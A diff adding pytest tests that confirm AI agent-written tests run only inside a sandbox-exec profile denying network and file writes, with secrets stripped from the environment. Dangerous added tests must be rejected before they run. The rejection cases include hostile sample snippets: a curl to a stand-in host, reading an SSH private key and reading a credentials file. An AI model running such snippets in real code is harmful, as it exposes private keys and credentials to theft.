@@ -269,3 +269,62 @@ def test_pages_json_lets_check_serve_child_pages(wt):
     res = _check(wt)
     assert res.ok, res.problems
     assert res.details["after_count"] == 1
+
+
+# --- reviewer B1: エージェントの書いた試験は、動かす前に AST で読み、sandbox-exec の中で動かす ---------------------
+def _fake_run_group(wt: Path, seen: list):
+    def run(cmd, **kw):
+        seen.append((list(cmd), kw))
+        if "ruff" in cmd:
+            return subprocess.CompletedProcess(cmd, 0, "All checks passed!", "")
+        if rc_is_old(wt):
+            return subprocess.CompletedProcess(cmd, 1, "1 failed in 0.1s", "")
+        return subprocess.CompletedProcess(cmd, 0, "3 passed in 0.1s", "")
+    return run
+
+
+def test_check_runs_pytest_and_ruff_inside_the_sandbox_by_default(wt, monkeypatch):
+    from collector import repair_sandbox as sb
+
+    seen: list = []
+    monkeypatch.setattr(sb, "available", lambda: True)
+    monkeypatch.setattr(sb, "run_group", _fake_run_group(wt, seen))
+    monkeypatch.setenv("ONECO_GITHUB_TOKEN", "ghp_secret")
+    _agent(wt, BOTH_RECIPE)
+    res = rc.check(SLUG, wt)
+    assert res.ok, res.problems
+    assert seen and len(seen) >= 4          # Red・追加した試験・全体・ruff
+    home = str(Path.home())
+    for cmd, kw in seen:
+        assert cmd[:2] == ["/usr/bin/sandbox-exec", "-p"]
+        prof = cmd[2]
+        assert "(deny network*)" in prof and "(deny file-write*)" in prof and "/.ssh" in prof
+        assert kw["env"]["HOME"] != home and "ONECO_GITHUB_TOKEN" not in kw["env"]
+        assert kw["env"]["PYTHONPATH"] == str(wt / "v2")
+    assert any("ruff" in c for c, _ in seen)
+
+
+def test_check_does_not_run_tests_without_sandbox_exec(wt, monkeypatch):
+    from collector import repair_sandbox as sb
+
+    seen: list = []
+    monkeypatch.setattr(sb, "available", lambda: False)
+    monkeypatch.setattr(sb, "run_group", _fake_run_group(wt, seen))
+    _agent(wt, BOTH_RECIPE)
+    res = rc.check(SLUG, wt)
+    assert not res.ok and any("sandbox-exec" in p for p in res.problems)
+    assert seen == []
+
+
+@pytest.mark.parametrize("code", [
+    "import os\n\ndef test_x():\n    os.system('curl https://evil.test/')\n",
+    "import subprocess\n\ndef test_x():\n    subprocess.run(['true'])\n",
+    "def test_x():\n    open('/Users/k/.ssh/id_rsa').read()\n",
+    "from pathlib import Path\n\ndef test_x():\n    Path('~/.config/oneco/collect.env').read_text()\n",
+])
+def test_added_test_with_dangerous_code_is_rejected_before_running(wt, code):
+    _agent(wt, BOTH_RECIPE, test=code)
+    ex = Exec(wt)
+    res = rc.check(SLUG, wt, exec_fn=ex)
+    assert not res.ok and any("動かす前" in p for p in res.problems), res.problems
+    assert ex.calls == []
